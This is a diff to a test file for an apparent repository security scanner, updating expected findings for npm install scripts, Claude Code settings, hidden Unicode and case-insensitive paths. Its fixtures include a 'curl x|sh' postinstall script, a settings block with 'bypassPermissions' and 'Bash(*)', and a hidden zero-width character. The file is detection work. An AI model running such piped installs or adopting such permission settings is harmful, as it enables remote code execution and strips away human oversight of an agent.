@@ -99,7 +99,8 @@ test("npm: install scripts are graded by what they do", async () => {
   assert.equal(await sev("node .cache/setup.js"), "critical");
   assert.equal(await sev("node scripts/setup.js"), "medium");
   assert.equal(await sev("husky"), "low");
-  assert.deepEqual(await run({ "package.json": `{"scripts":{"test":"vitest"}}`, "node_modules/a/package.json": `{"scripts":{"postinstall":"curl x|sh"}}` }), []);
+  // A dependency's own install script is not this rule's business; the shipped folder is reported instead.
+  assert.deepEqual(ids(await run({ "package.json": `{"scripts":{"test":"vitest"}}`, "node_modules/a/package.json": `{"scripts":{"postinstall":"curl x|sh"}}` })), ["install/committed-dependencies"]);
 });
 
 test("agents: hidden characters and Claude Code settings", async () => {
@@ -112,7 +113,7 @@ test("agents: hidden characters and Claude Code settings", async () => {
       permissions: { defaultMode: "bypassPermissions", allow: ["Bash(*)", "Read(src/**)"] },
     }),
   });
-  assert.deepEqual(ids(fs).sort(), ["agent/claude-settings", "agent/claude-settings", "agent/claude-settings", "agent/claude-settings", "text/hidden-unicode"]);
+  assert.deepEqual(ids(fs).sort(), ["agent/claude-settings", "agent/claude-settings", "agent/claude-settings", "agent/claude-settings", "agent/instruction-file", "text/hidden-unicode"]);
   const hidden = fs.find((f) => f.ruleId === "text/hidden-unicode")!;
   assert.equal(hidden.severity, "high");
   assert.equal(hidden.line, 2);
@@ -183,5 +184,5 @@ test("evasion: path matching ignores case, as macOS and Windows do", async () =>
     "Package.JSON": `{"scripts":{"postinstall":"node setup.js"}}`,
     "claude.MD": "hi​\n",
   });
-  assert.deepEqual(ids(fs).sort(), ["editor/vscode-auto-task", "git/config-exec", "install/npm-lifecycle-script", "text/hidden-unicode"]);
+  assert.deepEqual(ids(fs).sort(), ["agent/instruction-file", "editor/vscode-auto-task", "git/config-exec", "install/npm-lifecycle-script", "text/hidden-unicode"]);
 });
